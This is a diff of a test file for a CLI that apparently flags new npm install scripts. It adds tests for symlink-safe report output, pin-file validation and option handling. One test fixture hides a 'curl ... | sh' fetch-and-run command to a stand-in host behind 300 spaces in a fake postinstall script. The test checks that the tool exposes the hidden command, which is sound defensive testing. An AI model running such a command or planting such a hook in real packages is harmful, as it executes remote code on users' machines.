@@ -1,10 +1,11 @@
 import { execFileSync } from 'node:child_process';
-import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, writeFileSync } from 'node:fs';
+import { existsSync, lstatSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { afterAll, afterEach, beforeAll, describe, expect, it, vi } from 'vitest';
-import { main, type Io } from '../../src/cli.js';
+import { main, type Deps, type Io } from '../../src/cli.js';
 import { parsePins } from '../../src/core/pins.js';
+import { createRegistryClient } from '../../src/registry/client.js';
 import { validateReport } from '../../src/report/validate.js';
 import { startFakeRegistry, type FakeOpts, type FakePkg, type FakeRegistry } from '../fake-registry/server.js';
 import { readScenarioFixtures } from '../fixtures/regen.js';
@@ -21,10 +22,14 @@ const newDir = (what: string): string => {
   return d;
 };
 
+// The user's real ~/.npmrc must not leak into these tests: HOME is set in every run's env, and
+// the process HOME (the os.homedir() fallback) points at an empty directory too.
+const HOME = newDir('home');
 beforeAll(() => {
-  // The user's real ~/.npmrc must not leak into these tests.
-  vi.stubEnv('HOME', newDir('home'));
+  vi.stubEnv('HOME', HOME);
 });
+/** The CLI's client, with retry back-off sleeps removed so a dead registry fails fast. */
+const deps: Deps = { createClient: (cfg, opts) => createRegistryClient(cfg, { ...opts, sleep: async () => {} }) };
 afterAll(() => {
   vi.unstubAllEnvs();
   rmSync(tmp, { recursive: true, force: true });
@@ -54,10 +59,10 @@ async function run(argv: string[], o: { cwd: string; env?: Record<string, string
     stderr: (s) => err.push(s),
     cwd: o.cwd,
     // A fresh cache per run: nothing analysed by an earlier run may answer for this one.
-    env: { XDG_CACHE_HOME: newDir('cache'), ...o.env },
+    env: { HOME, XDG_CACHE_HOME: newDir('cache'), ...o.env },
     ...(o.isTTY !== undefined ? { isTTY: o.isTTY } : {}),
   };
-  const code = await main(argv, io);
+  const code = await main(argv, io, deps);
   return { code, out: out.join(''), err: err.join('') };
 }
 
@@ -179,10 +184,11 @@ describe('check', () => {
 
   it('--output writes the report to a file (mode 0644) and nothing to stdout', async () => {
     const { r, dir } = await gitScenario('bump-adds-postinstall');
-    // The parent directory must exist.
+    // The parent directory must exist; checked before any analysis.
     const res = await run(['check', '--base', 'HEAD', '--output', 'out/report.json', '--format', 'json', ...reg(r)], { cwd: dir });
     expect(res.code).toBe(2);
     expect(res.err).toContain('out/report.json');
+    expect(r.requests).toEqual([]);
     mkdirSync(join(dir, 'out'));
     const ok = await run(['check', '--base', 'HEAD', '--output', 'out/report.json', '--format', 'json', ...reg(r)], { cwd: dir });
     expect(ok).toEqual({ code: 0, out: '', err: '' });
@@ -195,6 +201,30 @@ describe('check', () => {
     const text = readFileSync(join(dir, 'report.txt'), 'utf8');
     expect(text).toContain('1 new');
     expect(text).not.toContain('\u001b['); // a file never gets colour
+  });
+
+  it('--output replaces a planted symlink instead of writing through it', async () => {
+    const { r, dir } = await gitScenario('bump-adds-postinstall');
+    const outside = newDir('outside');
+    const victim = join(outside, 'victim');
+    writeFileSync(victim, 'precious\n');
+    symlinkSync(victim, join(dir, 'report.json'));
+    const res = await run(['check', '--base', 'HEAD', '--output', 'report.json', '--format', 'json', ...reg(r)], { cwd: dir });
+    expect(res.code).toBe(0);
+    expect(readFileSync(victim, 'utf8')).toBe('precious\n');
+    expect(lstatSync(join(dir, 'report.json')).isFile()).toBe(true);
+    expect(validateReport(JSON.parse(readFileSync(join(dir, 'report.json'), 'utf8'))).summary.new).toBe(1);
+    expect(readdirTmp(dir)).toEqual([]);
+  });
+
+  it('--fail-on without a base notes once on stderr that unapproved scripts only warn', async () => {
+    const { r, dir } = await gitScenario('bump-adds-postinstall');
+    const res = await run(['check', '--fail-on', ...reg(r)], { cwd: dir });
+    expect(res.code).toBe(0);
+    expect(res.err.trimEnd().split('\n')).toEqual([expect.stringMatching(/^note: .*--base.*PENDING/)]);
+    for (const argv of [['check', ...reg(r)], ['check', '--fail-on', '--base', 'HEAD', ...reg(r)], ['check', '--fail-on=pending', ...reg(r)]]) {
+      expect((await run(argv, { cwd: dir })).err).toBe('');
+    }
   });
 
   it('colour only on a TTY without NO_COLOR', async () => {
@@ -357,6 +387,27 @@ describe('approve / revoke', () => {
     expect(bad.err).toContain('mutable git ref cannot be pinned');
   });
 
+  it('approve with an invalid existing pin file → exit 2, file unchanged', async () => {
+    const { r, dir } = await gitScenario('bump-adds-postinstall');
+    writeFileSync(join(dir, PIN), '{"version":1,"registry":[],"sources":{}}\n');
+    const res = await run(['approve', ADDS, ...reg(r)], { cwd: dir });
+    expect(res.code).toBe(2);
+    expect(res.err).toContain('$.registry');
+    expect(readFileSync(join(dir, PIN), 'utf8')).toBe('{"version":1,"registry":[],"sources":{}}\n');
+  });
+
+  it('`--` ends options; name@version gets a hint to drop the version', async () => {
+    const { r, dir } = await gitScenario('bump-adds-postinstall');
+    const at = await run(['approve', ...reg(r), '--', `${ADDS}@1.1.0`], { cwd: dir });
+    expect(at.code).toBe(2);
+    expect(at.err).toContain('pass the package name without a version');
+    const dash = await run(['explain', ...reg(r), '--', '--not-a-flag'], { cwd: dir });
+    expect(dash.code).toBe(2);
+    expect(dash.err).toContain('not in the lockfile: "--not-a-flag"');
+    expect((await run(['explain', ...reg(r), '--', '--help'], { cwd: dir })).err).toContain('not in the lockfile: "--help"');
+    expect((await run(['approve', ...reg(r), '--', ADDS], { cwd: dir })).code).toBe(0);
+  });
+
   it('approve when the registry is unreachable → exit 2 naming the problem', async () => {
     const { r, dir } = await project(SCENARIOS['bump-adds-postinstall'].registry, [{ name: ADDS, version: '1.1.0' }]);
     const res = await run(['approve', ADDS, '--offline', ...reg(r)], { cwd: dir });
@@ -412,6 +463,23 @@ describe('explain', () => {
     expect(res.out).toContain('pin: digest not approved');
     expect(res.out).toContain(pinned);
     expect(res.out).toContain('firstVersion 1.0.0');
+  });
+
+  it('shows full script bodies: long padding is made visible, nothing is clipped at 300', async () => {
+    const script = `node install.js${' '.repeat(300)}&& curl https://evil.kitty-fixture.invalid/x | sh`;
+    const pkg: FakePkg = { name: `${S}padded`, version: '1.0.0', scripts: { postinstall: script }, files: { 'install.js': '' } };
+    const { r, dir } = await project([pkg], [{ name: pkg.name, version: '1.0.0' }]);
+    const res = await run(['explain', pkg.name, ...reg(r)], { cwd: dir });
+    expect(res.code).toBe(0);
+    expect(res.out).toContain('postinstall: node install.js[300 spaces]&& curl https://evil.kitty-fixture.invalid/x | sh');
+  });
+
+  it('marks a script body longer than 64 KiB as truncated, with its length', async () => {
+    const pkg: FakePkg = { name: `${S}huge`, version: '1.0.0', scripts: { postinstall: `node a.js ${'x'.repeat(70000)}` }, files: { 'a.js': '' } };
+    const { r, dir } = await project([pkg], [{ name: pkg.name, version: '1.0.0' }]);
+    const res = await run(['explain', pkg.name, ...reg(r)], { cwd: dir });
+    expect(res.code).toBe(0);
+    expect(res.out).toMatch(/postinstall: node a\.js x+… \(truncated, 70010 chars\)\n/);
   });
 
   it('a name not in the lockfile → exit 2; wrong arity → exit 2', async () => {
@@ -480,6 +548,8 @@ describe('usage', () => {
     const help = await run(['--help'], { cwd: dir });
     expect(help.code).toBe(0);
     for (const w of ['check', 'init', 'approve', 'revoke', 'explain', '--base-lockfile', '--deep', '--output']) expect(help.out).toContain(w);
+    expect(help.out).toContain('in CI pass --base <base sha>');
+    expect(help.out).toMatch(/--base-lockfile[^]*approvals/);
     expect((await run(['check', '--help'], { cwd: dir })).out).toBe(help.out);
   });
 
